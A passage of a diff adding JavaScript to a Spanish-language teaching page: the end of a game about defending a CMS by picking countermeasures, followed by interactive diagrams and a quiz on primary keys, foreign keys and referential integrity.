+          pintarAmenazas();
+          hud();
+        }, 100);
+
+        generador = setInterval(() => {
+          if (!st.corriendo) return;
+          const max = st.oleada === 1 ? 2 : st.oleada === 2 ? 3 : 4;
+          if (st.amenazas.length < max) aparecer();
+        }, 2800);
+      }
+
+      function defender(cod) {
+        if (!st.corriendo) return;
+        const i = st.amenazas.findIndex(a => a.id === st.sel);
+        if (i === -1) { log('No hay ninguna amenaza seleccionada.'); return; }
+        const a = st.amenazas[i];
+        if (a.solucion === cod) {
+          const ganados = 100 * st.racha;
+          st.puntos += ganados;
+          st.racha = Math.min(5, st.racha + 1);
+          st.neutralizadas++;
+          log(`🛡️ Neutralizado: ${a.nombre} (+${ganados} pts · racha x${st.racha})`, '#059669');
+          st.amenazas.splice(i, 1);
+          st.sel = st.amenazas.length ? st.amenazas[0].id : null;
+        } else {
+          st.racha = 1;
+          st.hp = Math.max(0, st.hp - 8);
+          log(`❌ Contramedida incorrecta para "${a.nombre}" (−8 %)`, '#d97706');
+          sacudir();
+          if (st.hp <= 0) { hud(); terminar(false); return; }
+        }
+        pintarAmenazas();
+        hud();
+      }
+
+      function terminar(victoria) {
+        detener();
+        mostrar('fin');
+        $('t2-fin-puntos').textContent = st.puntos;
+        if (victoria) {
+          $('t2-fin-titulo').textContent = '🏆 ¡CMS protegido con éxito!';
+          $('t2-fin-titulo').style.color = 'var(--ok)';
+          $('t2-fin-resumen').textContent = `Resististe las 3 oleadas, neutralizaste ${st.neutralizadas} amenazas y el servidor terminó con ${st.hp} % de integridad.`;
+        } else {
+          $('t2-fin-titulo').textContent = '💀 Servidor comprometido';
+          $('t2-fin-titulo').style.color = 'var(--err)';
+          $('t2-fin-resumen').textContent = `Los atacantes lograron entrar después de que neutralizaras ${st.neutralizadas} amenazas. Recuerda: cada ataque tiene su defensa exacta.`;
+        }
+      }
+
+      raiz.addEventListener('click', e => {
+        if (e.target.closest('[data-t2="iniciar"]')) { iniciar(); return; }
+        const def = e.target.closest('[data-def]');
+        if (def) { defender(def.dataset.def); return; }
+        const am = e.target.closest('[data-amenaza]');
+        if (am && st.corriendo) { st.sel = Number(am.dataset.amenaza); pintarAmenazas(); }
+      });
+
+      document.addEventListener('keydown', e => {
+        if (!st.corriendo) return;
+        const mapa = { '1': 'WAF_SQLI', '2': 'PARCHE', '3': 'DOS_PASOS', '4': 'XSS', '5': 'PERMISOS' };
+        if (mapa[e.key]) defender(mapa[e.key]);
+      });
+
+      // Si se cambia de pestaña a mitad de partida, el juego se detiene
+      document.addEventListener('cambio-tema', () => {
+        if (st.corriendo) { detener(); mostrar('inicio'); }
+      });
+    })();
+
+    /* ===== Tema 3: diagramas interactivos ===== */
+    (() => {
+      const textosPartes = {
+        todo: '<strong>Vista completa:</strong> cada fila es un estudiante distinto, cada columna guarda un atributo, la <strong>PK</strong> identifica a cada estudiante y la <strong>FK</strong> lo conecta con su carrera.',
+        tabla: '<strong>Tabla (entidad):</strong> es el contenedor (<code>ESTUDIANTES</code>) que agrupa todos los datos de un mismo tipo de objeto del mundo real.',
+        col: '<strong>Columna (campo o atributo):</strong> define una propiedad, como <code>nombre</code>. Todos los valores de una columna tienen el mismo tipo de dato.',
+        fila: '<strong>Fila (registro o tupla):</strong> es un elemento completo e individual, por ejemplo <code>102 · Luis Pérez · luis@correo.edu · 2</code>.',
+        pk: '<strong>Llave primaria (PK):</strong> <code>id_estudiante</code> garantiza que cada fila sea única (101, 102, 103). Nunca se repite ni puede ser <code>NULL</code>.',
+        fk: '<strong>Llave foránea (FK):</strong> <code>id_carrera</code> guarda el identificador de una carrera que existe en la tabla <code>CARRERAS</code>. El valor <code>1</code> se repite porque Ana y Sofía estudian la misma carrera.'
+      };
+      const hl = { tabla: 't3-hl-tabla', col: 't3-hl-col', fila: 't3-hl-fila', pk: 't3-hl-pk', fk: 't3-hl-fk' };
+      const el = id => document.getElementById(id);
+
+      function marcarParte(parte) {
+        el('t3-parte-texto').innerHTML = textosPartes[parte];
+        el(hl.tabla).setAttribute('stroke', '#0d9488');
+        el(hl.tabla).setAttribute('stroke-width', '2.5');
+        el(hl.col).setAttribute('opacity', '0');
+        el(hl.fila).setAttribute('opacity', '0');
+        el(hl.pk).setAttribute('opacity', parte === 'todo' ? '0.5' : '0');
+        el(hl.fk).setAttribute('opacity', parte === 'todo' ? '0.5' : '0');
+        if (parte === 'tabla') {
+          el(hl.tabla).setAttribute('stroke', '#6366f1');
+          el(hl.tabla).setAttribute('stroke-width', '5');
+        } else if (parte !== 'todo') {
+          el(hl[parte]).setAttribute('opacity', '1');
+        }
+      }
+      document.querySelectorAll('#t3-partes .chip').forEach(chip => chip.addEventListener('click', () => {
+        document.querySelectorAll('#t3-partes .chip').forEach(c => c.classList.remove('activo'));
+        chip.classList.add('activo');
+        marcarParte(chip.dataset.parte);
+      }));
+      marcarParte('todo');
+
+      const carreras = {
+        '1': { y: 116, hijos: [1, 3], ys: [105, 189], msg: '✅ <strong>Carrera 1 (Software)</strong> está enlazada con 2 estudiantes: Ana Gómez y Sofía Ruiz. La llave foránea puede repetirse en la tabla hija.' },
+        '2': { y: 166, hijos: [2], ys: [147], msg: '✅ <strong>Carrera 2 (Diseño Gráfico)</strong> está enlazada con 1 estudiante (Luis Pérez) mediante <code>id_carrera = 2</code>.' },
+        '3': { y: 216, hijos: [4], ys: [231], msg: '✅ <strong>Carrera 3 (Redes y Seguridad)</strong> está enlazada con 1 estudiante (Mateo Vera) mediante <code>id_carrera = 3</code>.' },
+        '99': { y: null, hijos: [], ys: [], error: true, msg: '🚫 <strong>Error de integridad referencial:</strong> si intentas registrar un estudiante con <code>id_carrera = 99</code>, la base de datos lo rechaza porque ese ID no existe en la tabla padre <code>CARRERAS</code>.' }
+      };
+      const pintarFila = (rect, activa) => {
+        rect.setAttribute('fill', activa ? '#ccfbf1' : '#f9fafb');
+        rect.setAttribute('stroke', activa ? '#0d9488' : '#e5e7eb');
+        rect.setAttribute('stroke-width', activa ? '2.5' : '1.5');
+      };
+      function marcarCarrera(id) {
+        const c = carreras[id];
+        [1, 2, 3].forEach(n => pintarFila(document.querySelector(`#t3-p-${n} rect`), String(n) === id));
+        [1, 2, 3, 4].forEach(n => pintarFila(document.querySelector(`#t3-h-${n} rect`), c.hijos.includes(n)));
+        const flechas = el('t3-flechas');
+        if (c.error) {
+          flechas.innerHTML = `<rect x="320" y="96" width="128" height="72" rx="12" fill="#fef2f2" stroke="#dc2626" stroke-width="2"/>
+            <text x="384" y="124" text-anchor="middle" fill="#991b1b" font-size="13" font-weight="700">❌ BLOQUEADO</text>
+            <text x="384" y="144" text-anchor="middle" fill="#991b1b" font-size="11">El ID 99 no existe</text>
+            <text x="384" y="159" text-anchor="middle" fill="#991b1b" font-size="11">en CARRERAS</text>`;
+        } else {
+          flechas.innerHTML = `<circle cx="300" cy="${c.y}" r="5.5" fill="#d97706"/>` + c.ys.map(y =>
+            `<path d="M 304 ${c.y} C 380 ${c.y}, 386 ${y}, 465 ${y}" fill="none" stroke="#0d9488" stroke-width="3" marker-end="url(#t3-mFk)"/>`).join('');
+        }
+        const texto = el('t3-carrera-texto');
+        texto.innerHTML = c.msg;
+        texto.classList.toggle('error', Boolean(c.error));
+      }
+      document.querySelectorAll('#t3-carreras .chip').forEach(chip => chip.addEventListener('click', () => {
+        document.querySelectorAll('#t3-carreras .chip').forEach(c => c.classList.remove('activo'));
+        chip.classList.add('activo');
+        marcarCarrera(chip.dataset.carrera);
+      }));
+      marcarCarrera('1');
+
+      const acciones = {
+        restrict: '🛡️ <strong>ON DELETE RESTRICT</strong> (el comportamiento por defecto en MySQL): la base de datos <strong>cancela el borrado</strong> y lanza un error, porque Ana Gómez y Sofía Ruiz dependen de la Carrera 1. Primero hay que reasignarlas o borrarlas.',
+        cascade: '🌊 <strong>ON DELETE CASCADE</strong> (usar con cuidado): al borrar la Carrera 1, la base de datos <strong>borra automáticamente</strong> a Ana Gómez y Sofía Ruiz de <code>ESTUDIANTES</code> para no dejar registros huérfanos.',
+        setnull: '⚪ <strong>ON DELETE SET NULL</strong>: la Carrera 1 se borra y el <code>id_carrera</code> de Ana Gómez y Sofía Ruiz pasa a ser <code>NULL</code> (sin carrera), siempre que la columna acepte valores nulos.'
+      };
+      document.querySelectorAll('#t3-acciones .opcion').forEach(btn => btn.addEventListener('click', () => {
+        document.querySelectorAll('#t3-acciones .opcion').forEach(b => b.classList.remove('marcada'));
+        btn.classList.add('marcada');
+        el('t3-accion-texto').innerHTML = acciones[btn.dataset.accion];
+      }));
+      el('t3-accion-texto').innerHTML = acciones.restrict;
+    })();
+
+    /* ===== Tema 3: evaluación ===== */
+    crearEvaluacion({
+      raiz: 't3-juego',
+      titulo: 'Misión relacional',
+      descripcion: 'Conecta llaves, decide qué operaciones acepta la base de datos y demuestra que entiendes cómo se relacionan las tablas.',
+      tablasInspector: `<div class="ev-mini">
+        <table class="ev-tabla-mini"><caption>🔑 CARRERAS (padre)</caption><thead><tr><th>id_carrera (PK)</th><th>nombre</th></tr></thead>
+          <tbody><tr><td><b>1</b></td><td>Software</td></tr><tr><td><b>2</b></td><td>Diseño</td></tr><tr><td><b>4</b></td><td>Arquitectura</td></tr></tbody></table>
+        <table class="ev-tabla-mini"><caption>🔗 ESTUDIANTES (hija)</caption><thead><tr><th>id_estudiante (PK)</th><th>nombre</th><th>id_carrera (FK)</th></tr></thead>
+          <tbody><tr><td>101</td><td>Ana</td><td><b>1</b></td></tr><tr><td>102</td><td>Luis</td><td><b>2</b></td></tr></tbody></table>
+      </div>`,
+      items: [
+        { tipo: 'conectar', bloque: 'Conecta llaves', desc: 'Relación 1:N entre AUTORES y LIBROS',
+          instruccion: 'Haz clic primero en la PK de la tabla padre y luego en la FK que le corresponde.',
+          q: 'Un autor escribe muchos libros. Conecta la llave primaria con su llave foránea.',
+          padre: { nombre: 'AUTORES', cols: [{ n: 'id_autor', t: 'INT · PK', meta: true }, { n: 'nombre_autor', t: 'VARCHAR(80)' }, { n: 'nacionalidad', t: 'VARCHAR(50)' }] },
+          hija: { nombre: 'LIBROS', rol: 'hija', cols: [{ n: 'id_libro', t: 'INT · PK' }, { n: 'titulo', t: 'VARCHAR(120)' }, { n: 'id_autor', t: 'INT · FK', meta: true }, { n: 'anio_publicacion', t: 'INT' }] },
+          esperado: 'AUTORES.id_autor → LIBROS.id_autor',
+          explica: '<code>LIBROS.id_autor</code> (FK) apunta a <code>AUTORES.id_autor</code> (PK): cada libro sabe quién lo escribió.' },
+        { tipo: 'conectar', bloque: 'Conecta llaves', desc: 'Relación 1:N entre DEPARTAMENTOS y EMPLEADOS',
+          instruccion: 'Haz clic primero en la PK de la tabla padre y luego en la FK que le corresponde.',
+          q: 'Cada empleado pertenece a un departamento. Conecta las llaves.',
+          padre: { nombre: 'DEPARTAMENTOS', cols: [{ n: 'cod_depto', t: 'INT · PK', meta: true }, { n: 'nombre_depto', t: 'VARCHAR(60)' }, { n: 'ubicacion', t: 'VARCHAR(60)' }] },
+          hija: { nombre: 'EMPLEADOS', rol: 'hija', cols: [{ n: 'id_empleado', t: 'INT · PK' }, { n: 'nombre', t: 'VARCHAR(90)' }, { n: 'salario', t: 'DECIMAL' }, { n: 'cod_depto', t: 'INT · FK', meta: true }] },
+          esperado: 'DEPARTAMENTOS.cod_depto → EMPLEADOS.cod_depto',
+          explica: 'La FK <code>cod_depto</code> va en el lado "muchos" de la relación: la tabla <code>EMPLEADOS</code>.' },
+        { tipo: 'conectar', bloque: 'Conecta llaves', desc: 'Tabla puente DETALLE_PEDIDO',
+          instruccion: 'Haz clic primero en la PK de la tabla padre y luego en la FK que le corresponde.',
+          q: 'Conecta la PK de PRODUCTOS con la FK correcta dentro de la tabla puente.',
+          padre: { nombre: 'PRODUCTOS', cols: [{ n: 'id_producto', t: 'INT · PK', meta: true }, { n: 'nombre_prod', t: 'VARCHAR(80)' }, { n: 'precio', t: 'DECIMAL' }] },
+          hija: { nombre: 'DETALLE_PEDIDO', rol: 'puente', cols: [{ n: 'id_detalle', t: 'INT · PK' }, { n: 'id_pedido', t: 'INT · FK' }, { n: 'id_producto', t: 'INT · FK', meta: true }, { n: 'cantidad', t: 'INT' }] },
+          esperado: 'PRODUCTOS.id_producto → DETALLE_PEDIDO.id_producto',
+          explica: 'La tabla puente <code>DETALLE_PEDIDO</code> une pedidos y productos con dos llaves foráneas; la de productos es <code>id_producto</code>.' },
+        { tipo: 'inspector', bloque: 'Integridad SQL', desc: 'INSERT con una FK que no existe (99)',
+          instruccion: 'Mira las tablas y decide si la base de datos debe permitir o rechazar la sentencia.',
+          contexto: 'Se intenta registrar un estudiante con una carrera que no existe en la tabla padre:',
+          sql: "INSERT INTO estudiantes (id_estudiante, nombre, id_carrera) VALUES (105, 'Carlos', 99);",
+          valido: false, explica: 'Se rechaza: no existe <code>id_carrera = 99</code> en <code>CARRERAS</code>. Viola la integridad referencial.' },
+        { tipo: 'inspector', bloque: 'Integridad SQL', desc: 'INSERT que repite una FK válida (1)',
+          instruccion: 'Mira las tablas y decide si la base de datos debe permitir o rechazar la sentencia.',
+          contexto: 'Se intenta inscribir a otra estudiante en la Carrera 1, donde ya está Ana:',
+          sql: "INSERT INTO estudiantes (id_estudiante, nombre, id_carrera) VALUES (106, 'Elena', 1);",
+          valido: true, explica: 'Se permite: en una relación 1:N la llave foránea sí puede repetirse, y el ID <code>1</code> existe en el padre.' },
+        { tipo: 'inspector', bloque: 'Integridad SQL', desc: 'DELETE con ON DELETE RESTRICT',
+          instruccion: 'Mira las tablas y decide si la base de datos debe permitir o rechazar la sentencia.',
+          contexto: 'La llave foránea tiene <code>ON DELETE RESTRICT</code>. Se intenta borrar la Carrera 2, donde está inscrito Luis:',
+          sql: 'DELETE FROM carreras WHERE id_carrera = 2;',
+          valido: false, explica: 'Se rechaza: <code>RESTRICT</code> impide borrar un registro padre que todavía tiene hijos.' },
+        { tipo: 'inspector', bloque: 'Integridad SQL', desc: 'INSERT con la PK en NULL',
+          instruccion: 'Mira las tablas y decide si la base de datos debe permitir o rechazar la sentencia.',
+          contexto: 'Se intenta crear una carrera nueva dejando su llave primaria vacía:',
+          sql: "INSERT INTO carreras (id_carrera, nombre) VALUES (NULL, 'Robótica');",
+          valido: false, explica: 'Se rechaza: una llave primaria es obligatoria y nunca puede ser <code>NULL</code>.' },
+        { tipo: 'quiz', bloque: 'Arquitectura', desc: 'Dónde va la FK en una relación 1:N',
+          q: 'En una relación uno a muchos entre HOSPITALES y DOCTORES, ¿en qué tabla va la llave foránea?',
+          opts: ['En DOCTORES (el lado muchos)', 'En HOSPITALES (el lado uno)', 'En ambas tablas, obligatoriamente', 'No hace falta llave foránea'],
+          ans: 0, explica: 'Regla de oro: en una relación 1:N la FK va en el lado muchos (<code>DOCTORES.id_hospital</code>).' },
+        { tipo: 'quiz', bloque: 'Arquitectura', desc: 'Cómo resolver una relación N:M',
+          q: '¿Cómo se representa correctamente una relación muchos a muchos (N:M)?',
+          opts: ['Con una lista separada por comas en una sola celda', 'Con una tabla intermedia (puente) que tiene dos llaves foráneas', 'Eliminando las llaves primarias de ambas tablas', 'Duplicando la tabla por cada registro'],
+          ans: 1, explica: 'La tabla puente convierte la relación N:M en dos relaciones 1:N limpias.' },
+        { tipo: 'quiz', bloque: 'Arquitectura', desc: 'Comportamiento de ON DELETE CASCADE',
+          q: 'Si una llave foránea tiene ON DELETE CASCADE y se borra un registro de la tabla padre, ¿qué pasa?',
+          opts: ['La base de datos bloquea el borrado y lanza un error', 'La llave primaria pasa a valer cero', 'Se borran automáticamente todos los registros hijos relacionados', 'La tabla hija se desactiva temporalmente'],
+          ans: 2, explica: '<code>CASCADE</code> propaga el borrado del padre a todos sus registros hijos.' }
+      ]
+    });
+  </script>
+</body>
+</html>
